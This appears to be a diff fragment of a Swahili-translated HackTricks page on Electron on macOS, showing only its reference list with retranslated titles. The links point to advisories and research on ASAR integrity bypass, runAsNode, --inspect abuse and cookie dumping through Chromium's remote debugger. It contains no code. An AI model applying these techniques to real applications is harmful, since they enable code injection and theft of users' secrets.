-- [3] [Kukwepa ASAR Integrity kupitia mkanganyiko wa filetype (GHSA-7m48-wc93-9g85)](https://github.com/electron/electron/security/advisories/GHSA-7m48-wc93-9g85)
-- [4] [Taarifa kuhusu CVEs za 'runAsNode' - Electron](https://www.electronjs.org/blog/statement-run-as-node-cves)
-- [5] [DEF CON 31 - Kuweka macOS Privacy kwenye Electron - Silaha Mpya katika Hifadhi Yako ya Red Teaming - Wojciech Reguła](https://m.youtube.com/watch?v=VWQY5R2A6X8)
-- [6] [Environment Variables | Electron](https://www.electronjs.org/docs/latest/api/environment-variables#electron_run_as_node)
-- [7] [Kwa nini Electron apps haziwezi kuhifadhi siri zako kwa usiri: chaguo la --inspect](https://medium.com/@metnew/why-electron-apps-cant-store-your-secrets-confidentially-inspect-option-a49950d6d51f)
-- [8] [Ripoti ya HackerOne #1274695 - Utatuzi wa Electron ulitumiwa vibaya kupakua faili holela](https://hackerone.com/reports/1274695)
-- [9] [Mikono kwenye Mtungi wa Cookie: Kutoa Cookies kwa kutumia Chromium's Remote Debugger Port - SpecterOps](https://posts.specterops.io/hands-in-the-cookie-jar-dumping-cookies-with-chromiums-remote-debugger-port-34c4f468844e)
-- [10] [Kutafuta Chanzo cha Kushindwa kwa Utoaji wa Cookies kwa kutumia Chromium's Remote Debugger - slyd0g](https://slyd0g.medium.com/debugging-cookie-dumping-failures-with-chromiums-remote-debugger-8a4c4d19429f)
+- [1] [Fuse za Electron](https://www.electronjs.org/docs/latest/tutorial/fuses)
+- [2] [Kuingiza msimbo kwenye macOS kupitia mifumo ya wahusika wengine - TrustedSec](https://www.trustedsec.com/blog/macos-injection-via-third-party-frameworks)
+- [3] [Kukwepa uadilifu wa ASAR kupitia mkanganyiko wa aina ya faili (GHSA-7m48-wc93-9g85)](https://github.com/electron/electron/security/advisories/GHSA-7m48-wc93-9g85)
+- [4] [Taarifa kuhusu CVE za 'runAsNode' - Electron](https://www.electronjs.org/blog/statement-run-as-node-cves)
+- [5] [DEF CON 31 - Kugeuza macOS kuwa Electron: faragha kama silaha mpya katika ghala lako la timu nyekundu - Wojciech Reguła](https://m.youtube.com/watch?v=VWQY5R2A6X8)
+- [6] [Vigezo vya mazingira | Electron](https://www.electronjs.org/docs/latest/api/environment-variables#electron_run_as_node)
+- [7] [Kwa nini programu za Electron haziwezi kuhifadhi siri zako kwa usiri: chaguo la --inspect](https://medium.com/@metnew/why-electron-apps-cant-store-your-secrets-confidentially-inspect-option-a49950d6d51f)
+- [8] [Ripoti ya HackerOne #1274695 - Utatuzi wa hitilafu wa Electron umetumiwa vibaya kupakua faili zozote](https://hackerone.com/reports/1274695)
+- [9] [Mikono kwenye mtungi wa vidakuzi: Kuchota vidakuzi kwa kutumia mlango wa utatuzi wa mbali wa Chromium - SpecterOps](https://posts.specterops.io/hands-in-the-cookie-jar-dumping-cookies-with-chromiums-remote-debugger-port-34c4f468844e)
+- [10] [Utatuzi wa hitilafu za uchotaji wa vidakuzi kwa kutumia kitatuzi cha mbali cha Chromium - slyd0g](https://slyd0g.medium.com/debugging-cookie-dumping-failures-with-chromiums-remote-debugger-8a4c4d19429f)
 
 {{#include ../../../banners/hacktricks-training.md}}
